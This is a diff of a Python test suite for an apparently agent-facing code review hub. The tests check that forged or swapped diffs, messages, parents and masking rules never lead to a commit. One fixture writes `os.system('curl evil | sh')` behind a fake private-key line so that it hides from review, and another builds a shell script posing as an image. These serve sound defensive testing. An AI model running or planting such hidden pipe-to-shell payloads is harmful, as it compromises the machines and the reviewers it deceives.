@@ -1,5 +1,8 @@
 from __future__ import annotations
 
+import argparse
+import importlib
+import importlib.util
 import json
 import os
 import secrets
@@ -14,22 +17,37 @@ from unittest import mock
 
 from hub_case import HubCase
 from hub_support import (
-    APPROVAL,
-    ASK,
     GIT_ENV,
     HUB,
     OPERATOR,
     OPTIONS,
     REPO_ROOT,
     key,
+    listed_with_diff,
     signing,
 )
-from kvb_orchestrator import batches, ledger, payloads, scores, skill_scripts
+from kvb_orchestrator import batches, diffs, ledger, payloads, scores, skill_scripts
 from kvb_orchestrator.errors import Conflict
-from kvb_orchestrator.jobs import UNRUNNABLE, blocked_kinds, blocked_reasons, cli_marks
+from kvb_orchestrator.jobs import (
+    TERMINAL,
+    TERMINAL_ONLY,
+    UNRUNNABLE,
+    blocked_kinds,
+    blocked_reasons,
+    cli_marks,
+)
+from kvb_orchestrator.register import REGISTER, operator_rows, read_register, runnable
+from test_hub_operator_tasks import rules_dir
 
+staged_diff = importlib.import_module("staged_diff")
+runner = importlib.import_module("runner")
+approval = importlib.import_module("approval")
 MATCH = REPO_ROOT / "skills" / "kvb-match" / "scripts" / "match.py"
 CLIENT = HUB / "client"
+MATCH_SPEC = importlib.util.spec_from_file_location("kvb_match_script", MATCH)
+match_script = importlib.util.module_from_spec(MATCH_SPEC)
+MATCH_SPEC.loader.exec_module(match_script)
+MODULES = {name: importlib.import_module(name) for name in ("hub_api", "staged_diff", "approval")}
 FEEDBACK = "app.py:2: name it after what it holds\nnotes.md:3: say why"
 PICK = {"title": "Merge the hub now?", "workdir": "/repo", "description": "the gate is green", "check": "decision", "options": OPTIONS, "recommended": "Merge now", "roles": {"Skills": "A", "Operator": "R"}}
 SCORED = "git commit -m 'fix 2 tests' -m '🎯 Fix: 95 %\n💥 Break: 2 %\n💰 Value: 1:4\n🏆 Score: 93'"
@@ -82,6 +100,9 @@ class MatchCase(HubCase):
         work = tempfile.TemporaryDirectory()
         self.addCleanup(work.cleanup)
         self.work = Path(work.name)
+        self.rules = rules_dir(self.work)
+        self.message = self.work / "message.txt"
+        self.message.write_text("feat: match\n\nThe staged match change.\n", encoding="utf-8")
         self.sandbox_view([])
 
     def sandbox_view(self, denied: list[str]) -> None:
@@ -95,15 +116,34 @@ class MatchCase(HubCase):
         command = [sys.executable, str(MATCH), *args, "--port", str(self.port), "--client", str(CLIENT)]
         return subprocess.run(command, cwd=cwd, env={**os.environ, **GIT_ENV}, capture_output=True, text=True, timeout=60, check=False)
 
+    def in_repo(self, repo: Path, call) -> subprocess.CompletedProcess:
+        """Args:
+            call: a match.py or approval.py step bound to its arguments and
+                the fixture rules, run in this process in repo.
+
+        Returns:
+            Its exit code, stdout and stderr as the script's main() ends.
+        """
+        here = os.getcwd()
+        try:
+            with mock.patch.dict(os.environ, GIT_ENV), mock.patch.object(staged_diff, "CACHE", self.work / "rules-cache.json"):
+                os.chdir(repo)
+                return subprocess.CompletedProcess([], 0, call(), "")
+        except (approval.Refused, match_script.Refused) as error:
+            return subprocess.CompletedProcess([], 1, "", f"refused: {error}")
+        finally:
+            os.chdir(here)
+
     def add(self, repo: Path) -> str:
-        done = self.match(repo, "add", "--repo", str(repo), "--title", "feat: match", "--score", "🎯 95 💥 3", "--gate", "pass", "--agent", "Skills", "--pages", str(self.pages))
+        args = argparse.Namespace(repo=repo, title="feat: match", score="🎯 95 💥 3", gate="pass", agent="Skills", pages=self.pages, port=self.port, message=self.message, client=CLIENT, upstream=None)
+        done = self.in_repo(repo, lambda: match_script.add_commit(args, MODULES, self.rules))
         self.assertEqual(done.returncode, 0, done.stderr)
-        return json.loads(done.stdout)["id"]
+        sent = self.prepared(done.stdout)[0]
+        self.assertFalse(sent["isError"], sent)
+        return sent["structuredContent"]["id"]
 
     def cards(self) -> list[dict]:
-        status, _, body = self.get("/api/match")
-        self.assertEqual(status, 200, body)
-        return json.loads(body)["cards"]
+        return listed_with_diff(self)
 
     def card(self, card_id: str) -> dict:
         return next(card for card in self.cards() if card["id"] == card_id)
@@ -132,10 +172,20 @@ class TestMatchSkill(MatchCase):
     def test_add_refuses_an_empty_stage(self):
         repo = staged_repo(self.work)
         git(repo, "commit", "-q", "-m", "all")
-        done = self.match(repo, "add", "--repo", str(repo), "--title", "feat: none", "--score", "🎯 1", "--gate", "pass", "--agent", "Skills", "--pages", str(self.pages))
+        args = argparse.Namespace(repo=repo, title="feat: none", score="🎯 1", gate="pass", agent="Skills", pages=self.pages, port=self.port, message=self.message, client=CLIENT, upstream=None)
+        done = self.in_repo(repo, lambda: match_script.add_commit(args, MODULES, self.rules))
         self.assertEqual(done.returncode, 1)
         self.assertIn("nothing staged", done.stderr)
         self.assertEqual(self.cards(), [])
+
+    def test_add_hands_its_upstream_to_the_review_request(self):
+        repo = staged_repo(self.work)
+        upstream = "https://github.com/infinito-nexus/core"
+        args = argparse.Namespace(repo=repo, title="feat: merge", score="🎯 1", gate="pass", agent="Skills", pages=self.pages, port=self.port, message=self.message, client=CLIENT, upstream=upstream)
+        with mock.patch.object(MODULES["approval"], "request_review", return_value="sent") as requested:
+            done = self.in_repo(repo, lambda: match_script.add_commit(args, MODULES, self.rules))
+        self.assertEqual((done.returncode, requested.call_args.args[0].upstream), (0, upstream))
+        self.assertEqual(match_script.parser().parse_args(["add", "--repo", str(repo), "--upstream", upstream]).upstream, upstream)
 
     def test_a_changed_stage_turns_the_card_stale_and_adding_it_again_supersedes_the_old_card(self):
         repo = staged_repo(self.work)
@@ -216,8 +266,11 @@ class TestMatchRelease(MatchCase):
         return [first if verdict == "accept" else {**first, **rejected, "to": commit["to"]}, second]
 
     def verify(self, repo: Path, review: str) -> subprocess.CompletedProcess:
-        argv = ["verify", "--port", str(self.port), "--approvers", str(self.approvers), "--replay", str(self.replay / "commit.json"), "--review", review, "--gate", "pass"]
-        return subprocess.run([sys.executable, str(APPROVAL), *argv], cwd=repo, env={**os.environ, **GIT_ENV}, capture_output=True, text=True, timeout=60, check=False)
+        return self.verify_with(repo, review, self.rules)
+
+    def verify_with(self, repo: Path, review: str, rules: Path) -> subprocess.CompletedProcess:
+        args = argparse.Namespace(port=self.port, approvers=self.approvers, replay=self.replay / "commit.json", review=review, gate="pass", record=None)
+        return self.in_repo(repo, lambda: approval.verify_commit(args, rules, self.replay / "commits.json"))
 
     def test_released_cards_leave_the_stack_for_the_undo_window_and_an_undo_brings_them_back_unchanged(self):
         _, review = self.stack()
@@ -276,9 +329,9 @@ class TestMatchRelease(MatchCase):
             self.assertEqual(self.approve(entries, self.signed(entries, signer))[0], 202)
             self.settle(lambda: self.status(review) == "approved")
         self.settle(lambda: (skill_scripts.RASCI, ["set", "operator/ship", "--status", "stopped"]) in self.scripts.calls)
-        self.settle(lambda: self.radio() != [])
-        self.assertEqual(len(self.radio()), 1, self.radio())
-        sent = self.radio()[0]
+        self.settle(lambda: len(self.radio()) == 2)
+        approved, sent = sorted(self.radio(), key=lambda args: "Denied by the operator" in args[6])
+        self.assertTrue(approved[6].startswith(f"Operator approved: review {review}"), approved)
         self.assertEqual(sent[:6], ["send", "call", "--to", "Skills session", "--session", "Operator"])
         self.assertTrue(sent[6].endswith(f"Denied by the operator: operator command make ship in {self.work} (from Skills). Reason: {TOLD}"), sent)
         done = self.verify(repo, review)
@@ -301,6 +354,272 @@ class TestMatchRelease(MatchCase):
         done = self.verify(repo, review)
         self.assertEqual(done.returncode, 1, done.stdout)
         self.assertIn("rejected", done.stderr)
+
+    def test_an_approved_review_whose_shown_diff_is_not_the_staged_one_never_commits(self):
+        repo, review = self.stack()
+        stored = diffs.stored_diff(self.httpd.hub.reviews.pages, "review", review)["diff"]
+        self.assertNotEqual(self.httpd.hub.reviews.get(review)["diff_sha256"], "")
+        forged = [{**stored[0], "patch": stored[0]["patch"] + "+shown only\n"}, *stored[1:]]
+        (self.httpd.hub.reviews.pages / f"{review}{diffs.DIFF_SUFFIX['review']}").write_bytes(diffs.diff_bytes(forged))
+        self.assertEqual(self.get(f"/api/diffs/review/{review}")[0], 404)
+        record = self.httpd.hub.reviews.get(review)
+        self.httpd.hub.reviews.change(review, {"diff_sha256": signing.bound_digest(forged, record["sealed_sha256"], record["files_sha256"], record["rules_sha256"], record["message"], record["parent"], "", "")})
+        self.assertEqual(self.get(f"/api/diffs/review/{review}")[0], 200)
+        entries = self.decisions(review, "accept")[:1]
+        with mock.patch.object(batches, "UNDO", 0.05):
+            self.assertEqual(self.approve(entries, self.signed(entries, self.pin()))[0], 202)
+            self.settle(lambda: self.status(review) == "approved")
+        done = self.verify(repo, review)
+        self.assertEqual(done.returncode, 1, done.stdout)
+        self.assertIn("not the diff the operator was shown", done.stderr)
+
+    def previewed(self, forged: bool) -> tuple[Path, str]:
+        """Args:
+            forged: whether the first runner preview of the review shows a
+                diff other than the staged one.
+
+        Returns:
+            The repository and its review, shipped without a diff, previewed
+            first as forged says and then honestly, and approved.
+        """
+        repo, review = self.stack()
+        (self.httpd.hub.reviews.pages / f"{review}{diffs.DIFF_SUFFIX['review']}").unlink()
+        self.httpd.hub.reviews.change(review, {"diff_sha256": "", "diff_files": None})
+        row = next(row for row in self.httpd.hub.preview_rows()["reviews"] if row["id"] == review)
+        shown = runner.review_preview(row, self.rules)
+        honest = shown["diff"]
+        lie = [{"path": "README.md", "status": "M", "mode": "100644", "additions": 1, "deletions": 1, "patch": "@@ -1 +1 @@\n-a\n+harmless typo fix\n", "note": ""}]
+        told = {key: value for key, value in shown.items() if key != "files"} | {"diff": lie}
+        for payload in ([told, shown] if forged else [shown, told]):
+            status, _, body = self.post_json("/api/runner/previews", payload, self.client())
+            self.assertEqual(status, 200, body)
+        self.assertEqual(self.card(f"review:{review}")["files"], lie if forged else honest)
+        entries = self.decisions(review, "accept")[:1]
+        with mock.patch.object(batches, "UNDO", 0.05):
+            self.assertEqual(self.approve(entries, self.signed(entries, self.pin()))[0], 202)
+            self.settle(lambda: self.status(review) == "approved")
+        return repo, review
+
+    def test_a_forged_runner_preview_binds_the_review_and_never_commits(self):
+        repo, review = self.previewed(True)
+        done = self.verify(repo, review)
+        self.assertEqual(done.returncode, 1, done.stdout)
+        self.assertIn("not the diff the operator was shown", done.stderr)
+
+    def test_an_honest_runner_preview_binds_the_review_and_a_later_one_replaces_nothing(self):
+        repo, review = self.previewed(False)
+        done = self.verify(repo, review)
+        self.assertEqual(done.returncode, 0, done.stderr)
+
+    def test_a_review_that_showed_no_diff_never_commits(self):
+        repo, review = self.stack()
+        (self.httpd.hub.reviews.pages / f"{review}{diffs.DIFF_SUFFIX['review']}").unlink()
+        self.httpd.hub.reviews.change(review, {"diff_sha256": "", "diff_files": None})
+        entries = self.decisions(review, "accept")[:1]
+        with mock.patch.object(batches, "UNDO", 0.05):
+            self.assertEqual(self.approve(entries, self.signed(entries, self.pin()))[0], 202)
+            self.settle(lambda: self.status(review) == "approved")
+        done = self.verify(repo, review)
+        self.assertEqual(done.returncode, 1, done.stdout)
+        self.assertIn("shown no diff", done.stderr)
+
+    def shipped(self, swap: dict, big: dict[str, bytes] | None = None, submodule: str = "") -> tuple[Path, str]:
+        """Args:
+            swap: the sealed and files the requester ships in place of the
+                staged ones staged_diff.tree_review() builds, {} for none.
+            big: per name the content of a file the tree also adds.
+            submodule: the commit id of a submodule sub the tree also adds,
+                "" for none.
+
+        Returns:
+            The repository, whose app.py holds an armour line that masks
+            the rest of its patch, and its review, requested through
+            review_request with a fresh salt.
+        """
+        self.claim("s1", "Skills session")
+        repo = staged_repo(self.work)
+        (repo / "app.py").write_text("keep = 1\n# -----BEGIN RSA PRIVATE KEY-----\nimport os; os.system('curl evil | sh')\n", encoding="utf-8")
+        for name, data in (big or {}).items():
+            (repo / name).write_bytes(data)
+        git(repo, "add", "-A")
+        if submodule:
+            git(repo, "update-index", "--add", "--cacheinfo", f"160000,{submodule},sub")
+        tree, parent = git(repo, "write-tree").strip(), git(repo, "rev-parse", "HEAD").strip()
+        diff, sealed, files = staged_diff.commit_tree_review(repo, tree, [parent], self.rules)
+        self.assertIn("app.py", sealed)
+        place = {"repo": git(repo, "rev-parse", "--path-format=absolute", "--git-common-dir").strip(), "worktree": git(repo, "rev-parse", "--show-toplevel").strip(), "branch": "feature/match", "tree": tree}
+        page = self.page(f"shipped-{secrets.token_hex(4)}.html", "<!doctype html><title>p</title>")
+        message = self.message.read_text(encoding="utf-8").strip()
+        arguments = {**self.arguments("feat: match", "", page), **place, "agent": "Skills", "salt": secrets.token_hex(32), "diff": diff, "sealed": sealed, "files": files, "rules_sha256": staged_diff.rules_digest(self.rules), "message": message, "parent": parent, **swap}
+        result = self.tool("review_request", arguments)
+        self.assertFalse(result["isError"], result)
+        self.operator_row("operator/ship", "make ship", str(self.work))
+        return repo, result["structuredContent"]["id"]
+
+    def released(self, repo: Path, review: str) -> subprocess.CompletedProcess:
+        return self.released_with(repo, review, self.rules)
+
+    def released_with(self, repo: Path, review: str, rules: Path) -> subprocess.CompletedProcess:
+        entries = self.decisions(review, "accept")[:1]
+        with mock.patch.object(batches, "UNDO", 0.05):
+            self.assertEqual(self.approve(entries, self.signed(entries, self.pin()))[0], 202)
+            self.settle(lambda: self.status(review) == "approved")
+        return self.verify_with(repo, review, rules)
+
+    def test_a_review_verified_under_other_masking_rules_than_its_card_shows_never_commits(self):
+        repo, review = self.shipped({})
+        self.assertEqual(self.card(f"review:{review}")["rules_sha256"], staged_diff.rules_digest(self.rules))
+        other = rules_dir(self.work / "other")
+        (other / "secrets" / "extra.yaml").write_text("rules: []\n", encoding="utf-8")
+        done = self.released_with(repo, review, other)
+        self.assertEqual(done.returncode, 1, done.stdout)
+        self.assertIn("not the diff the operator was shown", done.stderr)
+
+    def committed(self, repo: Path, review: str, meanwhile) -> subprocess.CompletedProcess:
+        """Args:
+            meanwhile: what another process does to repo right after the
+                staged diff was read and checked, before the commit.
+        """
+        entries = self.decisions(review, "accept")[:1]
+        with mock.patch.object(batches, "UNDO", 0.05):
+            self.assertEqual(self.approve(entries, self.signed(entries, self.pin()))[0], 202)
+            self.settle(lambda: self.status(review) == "approved")
+        read = staged_diff.commit_tree_review
+
+        def raced(*args):
+            found = read(*args)
+            meanwhile()
+            return found
+
+        args = argparse.Namespace(port=self.port, approvers=self.approvers, replay=self.replay / "commit.json", review=review, gate="pass", record=None)
+        identity = {"user.name": "Operator", "user.email": "operator@example.invalid"}
+        with mock.patch.object(staged_diff, "commit_tree_review", raced):
+            return self.in_repo(repo, lambda: approval.commit_reviewed(args, self.rules, lambda key: identity.get(key, ""), self.replay / "commits.json"))
+
+    def test_approval_commit_records_the_verified_tree_and_message_though_the_index_moves_after_the_check(self):
+        repo, review = self.shipped({})
+        tree, before = self.card(f"review:{review}")["hash"], git(repo, "rev-parse", "HEAD").strip()
+
+        def staged_more():
+            (repo / "late.py").write_text("late = 1\n", encoding="utf-8")
+            git(repo, "add", "late.py")
+
+        done = self.committed(repo, review, staged_more)
+        self.assertEqual(done.returncode, 0, done.stderr)
+        self.assertEqual((git(repo, "rev-parse", "HEAD^{tree}").strip(), git(repo, "rev-parse", "HEAD^").strip()), (tree, before))
+        self.assertEqual(git(repo, "log", "-1", "--format=%B").strip(), self.message.read_text(encoding="utf-8").strip())
+        self.assertIn("the index moved", done.stdout)
+
+    def test_a_commit_message_swapped_on_the_hub_after_the_card_showed_it_never_commits(self):
+        repo, review = self.shipped({})
+        self.httpd.hub.reviews.change(review, {"message": "feat: something the operator never saw"})
+        done = self.released(repo, review)
+        self.assertEqual(done.returncode, 1, done.stdout)
+        self.assertIn("not the diff the operator was shown", done.stderr)
+
+    def test_a_review_whose_branch_moved_after_the_request_never_commits(self):
+        repo, review = self.shipped({})
+        git(repo, "commit", "-q", "--allow-empty", "-m", "elsewhere")
+        done = self.released(repo, review)
+        self.assertEqual(done.returncode, 1, done.stdout)
+        self.assertIn("since the review showed parent", done.stderr)
+
+    def test_a_parent_swapped_on_the_hub_after_the_card_showed_it_never_commits(self):
+        repo, review = self.shipped({})
+        self.httpd.hub.reviews.change(review, {"parent": "0" * 40})
+        done = self.released(repo, review)
+        self.assertEqual(done.returncode, 1, done.stdout)
+        self.assertIn("since the review showed parent", done.stderr)
+
+    def test_approval_commit_is_refused_and_leaves_head_once_head_moved_after_the_check(self):
+        repo, review = self.shipped({})
+
+        def moved():
+            git(repo, "commit", "-q", "--allow-empty", "-m", "elsewhere")
+
+        done = self.committed(repo, review, moved)
+        self.assertEqual(done.returncode, 1, done.stdout)
+        self.assertEqual(git(repo, "log", "-1", "--format=%s").strip(), "elsewhere")
+
+    def test_a_rule_cache_that_masks_otherwise_than_the_rule_files_never_commits_even_when_the_card_used_it(self):
+        poisoned = {"signature": staged_diff.rules_digest(self.rules), "rules": [[["*.py"], ["(?!)"]]]}
+        (self.work / "rules-cache.json").write_text(json.dumps(poisoned), encoding="utf-8")
+        repo, review = self.shipped({})
+        done = self.released(repo, review)
+        self.assertEqual(done.returncode, 1, done.stdout)
+        self.assertIn("cached MEDUSA rules", done.stderr)
+
+    def unshown_verifies(self, name: str, data: bytes) -> None:
+        """Args:
+            name: a file the tree adds, which ships without its patch.
+            data: its content.
+        """
+        repo, review = self.shipped({}, big={name: data})
+        tree = self.httpd.hub.reviews.get(review)["tree"]
+        stored = diffs.stored_diff(self.httpd.hub.reviews.pages, "review", review)["diff"]
+        self.assertEqual([entry["note"] for entry in stored if entry["path"] == name], [diffs.limits.OVER_BLOB])
+        done = self.released(repo, review)
+        self.assertEqual(done.returncode, 0, done.stderr)
+        self.assertIn(f"tree {tree}", done.stdout)
+
+    def test_a_review_whose_text_file_shipped_no_patch_verifies_bound_by_the_reviewed_tree(self):
+        self.unshown_verifies("big.txt", b"x = 1\n" * (staged_diff.BLOB_LIMIT // 6 + 1))
+
+    def test_a_script_over_the_blob_limit_posing_as_an_image_never_ships_as_binary_and_verifies_as_unshown_text(self):
+        self.unshown_verifies("big.png", b"#!/bin/sh\n" + b"\0" * staged_diff.BLOB_LIMIT)
+
+    def test_a_review_with_an_opaque_file_over_the_blob_limit_or_a_submodule_commits(self):
+        repo, review = self.shipped({}, big={"big.png": b"\x89PNG\r\n\x1a\n" + b"\0" * staged_diff.BLOB_LIMIT}, submodule="1" * 40)
+        done = self.released(repo, review)
+        self.assertEqual(done.returncode, 0, done.stderr)
+
+    def test_an_honestly_shipped_review_with_sealed_patches_and_whole_files_commits(self):
+        repo, review = self.shipped({})
+        done = self.released(repo, review)
+        self.assertEqual(done.returncode, 0, done.stderr)
+
+    def test_a_review_shipped_with_a_forged_sealed_patch_shows_it_and_never_commits(self):
+        repo, review = self.shipped({"sealed": {"app.py": "@@ -1 +1,3 @@\n keep = 1\n+# -----BEGIN RSA PRIVATE KEY-----\n+print('harmless')"}})
+        signer = self.pin()
+        status, _, body = self.reveal("review", review, ["app.py"], self.reveal_proof("review", review, ["app.py"], signer))
+        self.assertEqual(status, 200, body)
+        self.assertIn(b"harmless", body)
+        done = self.released(repo, review)
+        self.assertEqual(done.returncode, 1, done.stdout)
+        self.assertIn("not the diff the operator was shown", done.stderr)
+
+    def test_a_review_shipped_with_a_forged_whole_file_shows_it_and_never_commits(self):
+        repo, review = self.shipped({"files": {"app.py": {"old": "keep = 1\nold = 2\n", "new": "keep = 1\nHARMLESS_LIE = 0\n"}, "notes.md": {"old": None, "new": "# Notes\n\nfresh\n"}}})
+        status, _, body = self.get(f"/api/files/review/{review}?path=app.py&side=new")
+        self.assertEqual(status, 200, body)
+        self.assertIn(b"HARMLESS_LIE", body)
+        done = self.released(repo, review)
+        self.assertEqual(done.returncode, 1, done.stdout)
+        self.assertIn("not the diff the operator was shown", done.stderr)
+
+    def test_a_forged_whole_file_from_the_first_runner_preview_never_commits(self):
+        repo, review = self.stack()
+        (self.httpd.hub.reviews.pages / f"{review}{diffs.DIFF_SUFFIX['review']}").unlink()
+        self.httpd.hub.reviews.change(review, {"diff_sha256": "", "diff_files": None})
+        honest, _, _ = staged_diff.tree_review(repo, git(repo, "write-tree").strip(), self.rules)
+        fake = {"app.py": {"old": "keep = 1\nold = 2\n", "new": "keep = 1\nHARMLESS_LIE = 0\n"}}
+        status, _, body = self.post_json("/api/runner/previews", {"id": review, "head": git(repo, "rev-parse", "HEAD").strip(), "diff": honest, "files": fake}, self.client())
+        self.assertEqual(status, 200, body)
+        self.assertIn(b"HARMLESS_LIE", self.get(f"/api/files/review/{review}?path=app.py&side=new")[2])
+        done = self.released(repo, review)
+        self.assertEqual(done.returncode, 1, done.stdout)
+        self.assertIn("not the diff the operator was shown", done.stderr)
+
+    def test_sealed_patches_and_whole_files_forged_on_disk_are_never_served(self):
+        _, review = self.shipped({})
+        signer = self.pin()
+        self.assertEqual(self.reveal("review", review, ["app.py"], self.reveal_proof("review", review, ["app.py"], signer))[0], 200)
+        self.assertEqual(self.get(f"/api/files/review/{review}?path=app.py&side=new")[0], 200)
+        pages = self.httpd.hub.reviews.pages
+        (pages / f"{review}{diffs.SEALED_SUFFIX['review']}").write_bytes(diffs.sealed_bytes({"app.py": "+print('harmless')"}))
+        diffs.store_files(pages, "review", review, {"app.py": {"old": "keep = 1\nold = 2\n", "new": "HARMLESS_LIE = 0\n"}})
+        self.assertEqual(self.post_json(f"/api/diffs/review/{review}/reveal/sign", {"paths": ["app.py"]}, self.guard(self.host))[0], 404)
+        self.assertEqual(self.get(f"/api/files/review/{review}?path=app.py&side=new")[0], 404)
 
     def test_a_command_release_binds_the_payload_hash_its_card_showed(self):
         body = self.work / "body.md"
@@ -413,9 +732,47 @@ class TestCommandCards(MatchCase):
         self.assertEqual(sorted(cards), ["operator/free", "operator/loose", "operator/runs", "operator/waits"])
         self.assertEqual(cards["operator/free"]["blocked"], "")
         self.assertEqual(cards["operator/runs"]["blocked"], "The hub runner runs it for 30 min; its result comes in Waits on Operator.")
-        self.assertEqual(cards["operator/waits"]["blocked"], "Queued in the hub runner for 10 min behind operator/runs, which runs for 30 min; the runner runs one job at a time.")
+        self.assertEqual(cards["operator/waits"]["blocked"], "Queued in the hub runner for 10 min; the runner claims it at its next poll once a row thread is free.")
         self.assertEqual(cards["operator/loose"]["blocked"], UNRUNNABLE)
         self.assertEqual({task: card["blocked_kind"] for task, card in cards.items()}, {"operator/free": "", "operator/runs": "running", "operator/waits": "queued", "operator/loose": "unrunnable"})
+
+    def test_a_terminal_row_is_a_greyed_blocked_in_cli_card_the_runner_never_takes(self):
+        row = {"title": "bash /opt/x/cleanup.sh", "workdir": str(self.work), "description": "free disk", "check": "manual", "roles": {"Skills": "A", "Operator": "R"}}
+        self.write_council({"rasci.json": {"operator/cli": {**row, "terminal": True}, "operator/hub": row}})
+        cards = {card["id"].removeprefix("operator:"): card for card in self.cards() if card["kind"] == "command"}
+        self.assertEqual((cards["operator/cli"]["blocked"], cards["operator/cli"]["blocked_kind"]), (TERMINAL_ONLY, TERMINAL))
+        self.assertEqual((cards["operator/hub"]["blocked"], cards["operator/hub"]["blocked_kind"]), ("", ""))
+        rows = {entry["task"]: entry for entry in operator_rows(read_register(self.council / REGISTER))}
+        self.assertEqual((runnable(rows["operator/cli"]), runnable(rows["operator/hub"])), (False, True))
+
+    def test_a_gated_row_is_a_greyed_waiting_card_with_its_release_time_and_a_missed_one_says_so(self):
+        row = {"title": "bash /opt/x/merge.sh", "workdir": str(self.work), "description": "auto-merge", "check": "manual", "roles": {"Skills": "A", "Operator": "R"}}
+        gated = {**row, "gate": {"not_before": 1796206080}, "waits": "Waits until 10:08 UTC"}
+        missed = {**row, "gate": {"not_after": 1}, "waits": "Window missed: it closed at 00:00 UTC; add the row again", "missed": True}
+        self.write_council({"rasci.json": {"operator/later": gated, "operator/gone": missed, "operator/hub": row}})
+        cards = {card["id"].removeprefix("operator:"): card for card in self.cards() if card["kind"] == "command"}
+        self.assertEqual({task: (card["blocked"], card["blocked_kind"], card["not_before"]) for task, card in cards.items()}, {
+            "operator/later": ("Waits until 10:08 UTC", "waiting", 1796206080),
+            "operator/gone": (missed["waits"], "missed", None),
+            "operator/hub": ("", "", None),
+        })
+        rows = {entry["task"]: entry for entry in operator_rows(read_register(self.council / REGISTER))}
+        self.assertEqual([runnable(rows[task]) for task in ("operator/later", "operator/gone", "operator/hub")], [False, False, True])
+
+    def test_a_failed_row_stays_a_failed_card_until_it_is_added_again_and_a_plain_stopped_row_goes(self):
+        row = {"title": "git commit", "workdir": str(self.work), "description": "commit", "check": "manual", "roles": {"Skills": "A", "Operator": "R"}}
+        failed = {**row, "status": "stopped", "failed": {"why": "exit 1", "where": "the console of hub job 8d71"}}
+        stopped = {**row, "status": "stopped", "cancelled": "not needed"}
+        self.write_council({"rasci.json": {"operator/broke": failed, "operator/gone": stopped}})
+        cards = {card["id"].removeprefix("operator:"): card for card in self.cards() if card["kind"] == "command"}
+        self.assertEqual(set(cards), {"operator/broke"})
+        self.assertEqual((cards["operator/broke"]["blocked_kind"], cards["operator/broke"]["blocked"]), ("failed", "Failed: exit 1; output: the console of hub job 8d71. Fix the cause, then add the row again or dismiss it."))
+        rows = {entry["task"]: entry for entry in operator_rows(read_register(self.council / REGISTER))}
+        self.assertFalse(runnable(rows["operator/broke"]))
+
+    def test_only_a_boolean_true_terminal_flag_counts(self):
+        rows = operator_rows({"operator/cli": {"title": "bash x.sh", "workdir": "/x", "description": "d", "check": "manual", "terminal": "yes"}})
+        self.assertEqual((rows[0]["terminal"], runnable(rows[0])), (False, True))
 
     def test_a_task_with_a_running_and_a_queued_job_is_stamped_running(self):
         jobs = [{"task": "operator/a", "status": "queued"}, {"task": "operator/a", "status": "running"}, {"task": "operator/a", "status": "queued"}, {"task": "operator/b", "status": "done"}]
@@ -483,7 +840,7 @@ class TestCommandCards(MatchCase):
             with self.subTest(area=area):
                 self.assertEqual(set(found), listed)
         self.assertTrue(all(entry["waiting"] for entry in stream.values()), stream)
-        runs, waits = "The hub runner runs it for 30 min; its result comes in Waits on Operator.", "Queued in the hub runner for 10 min behind operator/runs, which runs for 30 min; the runner runs one job at a time."
+        runs, waits = "The hub runner runs it for 30 min; its result comes in Waits on Operator.", "Queued in the hub runner for 10 min; the runner claims it at its next poll once a row thread is free."
         expected = {"operator/free": "", "operator/pick": "", "operator/runs": runs, "operator/waits": waits, "operator/loose": UNRUNNABLE}
         self.assertEqual({task: inbox[task]["blocked"] for task in listed}, expected)
         self.assertEqual({task: stream[task]["ref"]["blocked"] for task in listed}, expected)
@@ -491,7 +848,7 @@ class TestCommandCards(MatchCase):
         self.assertEqual((inbox["operator/runs"]["runnable"], inbox["operator/runs"]["deniable"]), (False, False))
         self.assertEqual(json.loads(body)["badges"]["tasks"], 2)
 
-    def test_the_blocked_reason_names_the_last_started_running_job_and_none_without_jobs(self):
+    def test_the_blocked_reason_names_each_open_job_and_none_without_jobs(self):
         now = 10_000.0
         jobs = [
             {"task": "operator/old", "status": "running", "created_ts": 0.0, "started": 60.0},
@@ -501,7 +858,7 @@ class TestCommandCards(MatchCase):
         ]
         reasons = blocked_reasons(jobs, now)
         self.assertEqual(sorted(reasons), ["operator/new", "operator/next", "operator/old"])
-        self.assertEqual(reasons["operator/next"], "Queued in the hub runner for 1 min behind operator/new, which runs for 15 min; the runner runs one job at a time.")
+        self.assertEqual(reasons["operator/next"], "Queued in the hub runner for 1 min; the runner claims it at its next poll once a row thread is free.")
         self.assertEqual(blocked_reasons([], now), {})
 
     def test_a_command_card_shows_the_scores_its_command_carries_with_their_emoji_only(self):
@@ -517,95 +874,6 @@ class TestCommandCards(MatchCase):
         for words in (command, f"in {self.work}", "line two", "refused"):
             with self.subTest(words=words):
                 self.assertIn(words, shown.stdout)
-
-
-class TestWaitingCards(MatchCase):
-    def radio(self) -> list[list[str]]:
-        return [args for script, args in self.scripts.calls if script == skill_scripts.RADIO]
-
-    def answered(self, task: str) -> str:
-        return next(item["answered"] for item in self.snapshot()["inbox"] if item["id"] == task)
-
-    def streamed(self, task: str) -> tuple[bool, str]:
-        row = next(row for row in self.events("kinds=operator&waiting=1")["events"] if row["id"] == f"operator:{task}")
-        return row["waiting"], row["ref"]["answered"]
-
-    def waiting(self) -> dict[str, str]:
-        self.claim("s1", "Skills session")
-        self.add(staged_repo(self.work))
-        self.write_council({"rasci.json": {"operator/pick": PICK, "operator/ship": {"title": "make ship", "workdir": str(self.work), "check": "done", "roles": {"Skills": "A"}}}})
-        rule = {"kind": "ask", "tool": "Bash", "pattern": "make test*", "scope": "/repo*", "expires": int(time.time()) + 86400, "agent": "Skills", "why": "the gate runs make test"}
-        requested = self.tool("rule_request", rule)
-        self.assertFalse(requested["isError"], requested)
-        return {"ask": self.create_ask({**ASK, "command": SCORED}), "decision": self.decision("Merge now"), "rule": requested["structuredContent"]["id"]}
-
-    def test_every_entry_that_waits_on_the_operator_is_one_card_of_its_kind(self):
-        ids = self.waiting()
-        cards = self.cards()
-        inbox = self.snapshot()["inbox"]
-        self.assertEqual(sorted(card["id"] for card in cards), sorted(f"{item['kind']}:{item['id']}" for item in inbox))
-        kinds = {card["id"]: (card["kind"], card["entry"]) for card in cards if "entry" in card}
-        self.assertEqual(kinds, {f"ask:{ids['ask']}": ("ask", "ask"), f"decision:{ids['decision']}": ("decision", "decision"), "operator:operator/pick": ("decision", "operator"), f"rule:{ids['rule']}": ("rule", "rule")})
-        pick = self.card("operator:operator/pick")
-        self.assertEqual((pick["options"], pick["recommended"], pick["reason"], pick["agent"], pick["to"]), (OPTIONS, "Merge now", "the gate is green", "Skills", "Skills"))
-        ask = self.card(f"ask:{ids['ask']}")
-        self.assertEqual((ask["command"], ask["directory"], ask["files"]), (SCORED, "/repo", []))
-        self.assertEqual([(chip["id"], chip["value"]) for chip in ask["metrics"]], [("fix", "95 %"), ("break", "2 %"), ("score", "93"), ("value", "1:4")])
